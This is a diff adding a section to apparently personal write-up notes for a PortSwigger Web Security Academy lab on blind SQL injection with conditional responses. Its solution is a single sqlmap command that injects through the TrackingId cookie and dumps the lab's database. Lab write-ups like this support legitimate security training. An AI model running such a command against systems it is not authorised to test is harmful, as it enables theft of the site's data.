@@ -194,6 +194,22 @@ To solve the lab, perform a [SQL injection UNION](https://portswigger.net/web-se
 
 </details>
 
+<details>
+<summary>
+
+### Practitioner [lab](https://portswigger.net/web-security/sql-injection/blind/lab-conditional-responses):<br>Blind SQL injection with conditional responses
+
+</summary>
+
+- Solution (sqlmap)
+
+    1. Consulting [HackTricks](https://book.hacktricks.xyz/pentesting-web/sql-injection/sqlmap)
+        ```
+        sqlmap -u "https://uuid.web-security-academy.net/filter?category=Pets" --cookie "TrackingId=*" --dump
+        ```
+
+</details>
+
 > [!TIP]
 > When crafting payloads, portswigger's [cheat sheet](https://portswigger.net/web-security/sql-injection/cheat-sheet) can be used as reference.
 
